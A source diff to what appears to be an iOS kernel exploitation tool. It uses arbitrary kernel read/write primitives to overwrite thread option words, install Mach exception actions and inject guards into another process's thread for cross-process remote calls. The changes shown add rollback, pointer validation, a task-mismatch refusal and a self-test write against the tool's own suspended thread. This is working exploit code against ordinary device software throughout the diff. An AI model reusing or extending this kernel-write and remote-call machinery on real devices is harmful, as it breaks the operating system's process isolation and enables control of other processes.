@@ -326,25 +326,32 @@ static BOOL rc_target_disable_user_jop(uint64_t thread)
 static BOOL rc_target_clear_in_mach_exception(uint64_t thread)
 {
     if (!rc_kptr_ok(thread)) return NO;
+    uint64_t addr = thread + RC_THREAD_OPTIONS;
     uint64_t q = 0;
-    if (!rc_read_safe(thread + RC_THREAD_OPTIONS, &q, 8)) {
+    if (!rc_read_safe(addr, &q, 8)) {
         RCLog(@"tss: options read failed thread=%#llx", thread);
         return NO;
     }
     if (!(q & RC_TH_IN_MACH_EXCEPTION)) return YES;
     uint64_t desiredOptions = q & 0xffffULL & ~(uint64_t)RC_TH_IN_MACH_EXCEPTION;
-    int r0 = krw_kwrite64_exact(thread + RC_THREAD_OPTIONS, 0);
+    int r0 = krw_kwrite64_exact(addr, 0);
     uint64_t q1 = 0;
-    BOOL read1 = rc_read_safe(thread + RC_THREAD_OPTIONS, &q1, 8);
+    BOOL read1 = rc_read_safe(addr, &q1, 8);
     if (r0 != 0 || !read1 || (q1 & RC_TH_IN_MACH_EXCEPTION)) {
         RCLog(@"tss: exact zero failed q=%#llx r=%d now=%#llx", q, r0, q1);
+        // Restore the original scheduling word before aborting: the qword
+        // also carries wake_active/at_safe_point/sched_saved_run_weight.
+        krw_kwritebuf(addr, &q, 8);
         return NO;
     }
-    int r1 = krw_kmax64(thread + RC_THREAD_OPTIONS,
-                        (1ULL << 32) | desiredOptions);
+    int r1 = krw_kmax64(addr, (1ULL << 32) | desiredOptions);
     uint64_t q2 = 0;
-    BOOL read2 = rc_read_safe(thread + RC_THREAD_OPTIONS, &q2, 8);
+    BOOL read2 = rc_read_safe(addr, &q2, 8);
     BOOL ok = read2 && !(q2 & RC_TH_IN_MACH_EXCEPTION);
+    if (!ok) {
+        RCLog(@"tss: restore failed r=%d now=%#llx, rolling back", r1, q2);
+        krw_kwritebuf(addr, &q, 8);
+    }
     RCLog(@"tss: options %#llx zero r=%d -> %#llx max r=%d -> %#llx "
           "want=%#llx ok=%d", q, r0, q1, r1, q2, desiredOptions, ok);
     return ok;
@@ -900,8 +907,23 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
         // transport footprint minimal because model loads are flaky.
         usleep(700000);
         uint64_t actionsPtr = rc64_safe(targetTro + RC_TRO_EXC_ACTIONS);
-        installed = patched && kick == KERN_SUCCESS &&
-            rc_kptr_ok(actionsPtr);
+        BOOL actionsValid = rc_kptr_ok(actionsPtr);
+        if (actionsValid) {
+            uint64_t baPort = rc64_safe(actionsPtr +
+                RC_EA_STRIDE * RC_EXC_BAD_ACCESS_TYPE + RC_EA_PORT);
+            uint64_t gdPort = rc64_safe(actionsPtr +
+                RC_EA_STRIDE * RC_EXC_GUARD_TYPE + RC_EA_PORT);
+            // A NULL action port here is what the kernel later dereferences
+            // in thread_set_exception_ports/memcpy; abort before arming a
+            // guard rather than letting an unrelated process hit far=0.
+            actionsValid = baPort != 0 && gdPort != 0 &&
+                rc_kptr_ok(rc_unpac_ptr(baPort)) &&
+                rc_kptr_ok(rc_unpac_ptr(gdPort)) &&
+                rc_unpac_ptr(baPort) == rc_unpac_ptr(gdPort);
+            RCLog(@"install: action ports bad_access=%#llx guard=%#llx "
+                  "valid=%d", baPort, gdPort, actionsValid);
+        }
+        installed = patched && kick == KERN_SUCCESS && actionsValid;
         RCLog(@"install: actions ptr=%#llx installed=%d", actionsPtr,
               installed);
     }
@@ -1087,7 +1109,8 @@ static BOOL rc_session_start(rc_session *s, uint64_t thread, uint64_t tro,
     uint64_t arr = rc64_safe(tro + RC_TRO_EXC_ACTIONS);
     RCLog(@"session: task=%#llx tro_task@0x28=%#llx actions=%#llx", task,
           troTask, arr);
-    if (rc_kptr_ok(arr)) {
+    BOOL actionsOK = rc_kptr_ok(arr);
+    if (actionsOK) {
         for (int ty = 0; ty < 2; ty++) {
             int t = ty == 0 ? RC_EXC_BAD_ACCESS_TYPE : RC_EXC_GUARD_TYPE;
             uint64_t ea = arr + RC_EA_STRIDE * t;
@@ -1096,9 +1119,13 @@ static BOOL rc_session_start(rc_session *s, uint64_t thread, uint64_t tro,
                   "priv=%u hard=%u", t, rc_unpac_ptr(portRaw),
                   rc32_safe(ea + RC_EA_FLAVOR), rc32_safe(ea + RC_EA_BEHAVIOR),
                   rc32_safe(ea + 0x10), rc32_safe(ea + 0x14));
+            if (!rc_kptr_ok(rc_unpac_ptr(portRaw))) actionsOK = NO;
         }
     }
-    if (!task) return NO;
+    if (!task || !actionsOK || (troTask && troTask != task)) {
+        RCLog(@"session: refusing guard injection, actions/task mismatch");
+        return NO;
+    }
     if (!rc_inject_guard(thread, task)) return NO;
 
     rc_exception_message exc;
@@ -1287,6 +1314,57 @@ static uint64_t rc_msg(rc_session *s, uint64_t recv, const char *sel,
 #define RC_TABLE_MAX     0x140
 #define RC_PHASE_PAUSE_US (12 * 1000 * 1000ULL)
 
+// Verify the exact-zero and max ANE write graphs against a scratch kernel
+// qword owned by a suspended thread of this process before any cross-process
+// write.  The legacy RemoteCall chain assumes that krw_kwrite64_exact(addr, 0)
+// stores a literal zero and that krw_kmax64 stores the requested value; on an
+// unverified SoC a wrong graph can clear an adjacent kernel pointer and cause
+// an asynchronous data abort (far=0) in an unrelated process.  This probe
+// touches only our own suspended thread's lck_mtx_data word and restores it.
+static BOOL rc_write_graph_self_test(void)
+{
+    void *entry = dlsym(RTLD_DEFAULT, "getpid");
+    if (!entry) return NO;
+    pthread_t dummyPt = NULL;
+    if (pthread_create_suspended_np(&dummyPt, NULL,
+            (void *(*)(void *))entry, NULL) != 0) {
+        RCLog(@"write-graph: cannot create suspended probe thread");
+        return NO;
+    }
+    uint64_t thread = rc_thread_by_port(pthread_mach_thread_np(dummyPt));
+    if (!thread) {
+        RCLog(@"write-graph: cannot resolve probe thread");
+        pthread_cancel(dummyPt);
+        return NO;
+    }
+    uint64_t addr = thread + RC_THREAD_MUTEX_DATA;
+    uint64_t orig = 0;
+    if (!rc_read_safe(addr, &orig, 8)) {
+        RCLog(@"write-graph: cannot read probe qword");
+        pthread_cancel(dummyPt);
+        return NO;
+    }
+    int r0 = krw_kwrite64_exact(addr, 0);
+    uint64_t q0 = 0;
+    BOOL read0 = rc_read_safe(addr, &q0, 8);
+    uint64_t probe = (1ULL << 32) | 0x17ULL;
+    int r1 = krw_kmax64(addr, probe);
+    uint64_t q1 = 0;
+    BOOL read1 = rc_read_safe(addr, &q1, 8);
+    int r2 = krw_kwritebuf(addr, &orig, 8);
+    uint64_t q2 = 0;
+    BOOL read2 = rc_read_safe(addr, &q2, 8);
+    BOOL zeroOK = (r0 == 0 && read0 && q0 == 0);
+    BOOL maxOK = (r1 == 0 && read1 && q1 == probe);
+    BOOL restoreOK = (r2 == 0 && read2 && q2 == orig);
+    RCLog(@"write-graph: orig=%#llx zero=%d(q=%#llx r=%d) "
+          "max=%d(q=%#llx r=%d) restore=%d(q=%#llx r=%d) ok=%d",
+          orig, zeroOK, q0, r0, maxOK, q1, r1, restoreOK, q2, r2,
+          zeroOK && maxOK && restoreOK);
+    pthread_cancel(dummyPt);
+    return zeroOK && maxOK && restoreOK;
+}
+
 int rc_run(void (^progress)(NSInteger stage))
 {
     int ok = 0;
@@ -1298,6 +1376,10 @@ int rc_run(void (^progress)(NSInteger stage))
         @"Documents/EnableLegacyRemoteCall"];
     if (![[NSFileManager defaultManager] fileExistsAtPath:optIn]) {
         RCLog(@"demo: legacy RemoteCall gated off (no opt-in marker)");
+        return -1;
+    }
+    if (!rc_write_graph_self_test()) {
+        RCLog(@"demo: ANE write graph self-test failed; refusing cross-process writes");
         return -1;
     }
     KRWRemoteCallStackLayout stackLayout = {0};
